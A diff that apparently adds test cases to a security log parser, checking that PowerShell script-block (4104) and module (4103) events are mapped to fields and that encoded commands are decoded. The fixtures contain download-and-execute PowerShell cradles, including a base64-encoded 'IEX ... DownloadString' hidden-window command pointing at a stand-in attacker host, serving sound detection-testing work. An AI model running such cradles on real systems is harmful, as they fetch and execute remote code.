@@ -6,7 +6,7 @@ import sqlite3
 import tempfile
 
 from parser_core import (
-    parse_kv_text, parse_syslog_text,
+    parse_kv_text, parse_syslog_text, field_preview,
     DB, FieldMapper, fill_template, get_field_value, CANONICAL_FIELDS, INCIDENT_STATUSES, TRANSFORMS,
     find_unresolved_tag_spans, remove_unresolved_tags, sanitize_text, SANITIZE_CATEGORIES, SANITIZE_CATEGORY_LABELS,
     TEXT_TOOL_OPERATIONS, apply_text_tools,
@@ -2304,5 +2304,52 @@ for _label, _text in (("raw line", _ssh), ("wrapped", json.dumps({"message": _ss
 check("parse_kv_text unquotes values and opens up a nested msg='...'",
       parse_kv_text("a=1 b=\"two words\" msg='c=3 d=\"x\"'") == {"a": "1", "b": "two words", "c": "3", "d": "x", "audit_msg": "c=3 d=\"x\""})
 check("plain prose isn't mistaken for a syslog/key=value log", parse_syslog_text("just some words here") is None)
+
+
+# PowerShell: script block logging (4104) and module logging (4103), as NXLog/Chronicle forward them
+_ps_script = ("function Get-Thing([string] $u)\r\n{\r\n\t$wc = New-Object System.Net.WebClient\r\n"
+              "\t$wc.DownloadString(\"http://198.51.100.7/a.ps1\")\r\n}")
+_ps4104 = {"EventTime": "2026-12-04T12:02:09.407944-08:00", "Hostname": "app01.corp.contoso.com", "EventType": "VERBOSE",
+           "Severity": "DEBUG", "EventID": 4104, "SourceName": "Microsoft-Windows-PowerShell",
+           "Channel": "Microsoft-Windows-PowerShell/Operational", "Domain": "NT AUTHORITY", "AccountName": "SYSTEM",
+           "UserID": "S-1-5-18", "Message": "", "Category": "Execute a Remote Command", "MessageNumber": "1",
+           "MessageTotal": "1", "ScriptBlockText": _ps_script, "ScriptBlockId": "af1edbef-3dc1-471a-8fcc-eed0857f863c",
+           "EventReceivedTime": "2026-12-04 12:02:09", "SourceModuleName": "powershell", "SourceModuleType": "im_msvistalog"}
+_r = mapper.parse(json.dumps({"chronicle_log_type": "POWERSHELL", "message": json.dumps(_ps4104)}))
+_c = _r["canonical"]
+check("PowerShell 4104 is its own profile (not the generic Windows Security one) and keeps the whole script",
+      _r["label"] == "PowerShell Script Block (4104)" and _c["cmdline"] == _ps_script and _c["user"] == "SYSTEM"
+      and _c["host"] == "app01.corp.contoso.com" and _c["event_id"] == "4104" and _c["script_part"] == "1"
+      and _c["urls_and_ips"] == "http://198.51.100.7/a.ps1" and _c["log_type"] == "POWERSHELL" and not _r["warnings"])
+_enc = base64.b64encode("IEX (New-Object Net.WebClient).DownloadString('http://evil.example/x')".encode("utf-16-le")).decode()
+_ps4103 = {"EventTime": "2026-12-04T12:02:09-08:00", "Hostname": "ws01", "EventID": 4103,
+           "SourceName": "Microsoft-Windows-PowerShell", "Channel": "Microsoft-Windows-PowerShell/Operational",
+           "AccountName": "jdoe", "Domain": "CORP", "Severity": "INFO",
+           "ContextInfo": "        Severity = Informational\r\n        Host Name = ConsoleHost\r\n"
+                          "        Host Application = powershell.exe -NoP -W Hidden -enc " + _enc + "\r\n"
+                          "        Command Name = Invoke-WebRequest\r\n        Command Type = Cmdlet\r\n"
+                          "        Script Name = \r\n        User = CORP\\jdoe\r\n",
+           "Payload": "CommandInvocation(Invoke-WebRequest): \"Invoke-WebRequest\"\r\n"
+                      "ParameterBinding(Invoke-WebRequest): name=\"Uri\"; value=\"http://evil.example/x\"\r\n",
+           "EventReceivedTime": "2026-12-04 12:02:10", "SourceModuleType": "im_msvistalog"}
+_r = mapper.parse(json.dumps({"message": json.dumps(_ps4103)}))
+_c = _r["canonical"]
+check("PowerShell 4103: ContextInfo is split into fields and -enc is decoded",
+      _r["label"] == "PowerShell Command (4103)" and _c["user"] == "CORP\\jdoe" and _c["process"] == "powershell.exe"
+      and _c["command_name"] == "Invoke-WebRequest" and _c["event_type"] == "Invoke-WebRequest"
+      and _c["decoded_command"] == "IEX (New-Object Net.WebClient).DownloadString('http://evil.example/x')"
+      and _c["urls_and_ips"] == "http://evil.example/x" and _c["script_name"] == "")
+check("ps_encoded_command finds -EncodedCommand anywhere and ignores command lines without one",
+      TRANSFORMS["ps_encoded_command"]("C:\\x\\powershell.exe -ExecutionPolicy Bypass -EncodedCommand " + _enc).startswith("IEX")
+      and TRANSFORMS["ps_encoded_command"]("powershell.exe -File c:\\x.ps1") == "")
+check("program_from_cmdline handles quoted paths, paths with spaces and bare names",
+      TRANSFORMS["program_from_cmdline"]('"C:\\Program Files\\a b\\x.exe" /s') == "C:\\Program Files\\a b\\x.exe"
+      and TRANSFORMS["program_from_cmdline"]("C:\\Program Files\\a b\\x.exe /s") == "C:\\Program Files\\a b\\x.exe"
+      and TRANSFORMS["program_from_cmdline"]("cmd /c whoami") == "cmd")
+check("field_preview keeps short values and squeezes long multi-line ones onto one line",
+      field_preview("10.0.0.1") == "10.0.0.1"
+      and field_preview(_ps_script).startswith("function Get-Thing([string] $u) { $wc = New-Object")
+      and field_preview(_ps_script).endswith("(5 lines)") and "\n" not in field_preview(_ps_script)
+      and field_preview("x" * 300).endswith("...") and len(field_preview("x" * 300)) == 163)
 
 print("\nALL TESTS PASSED")
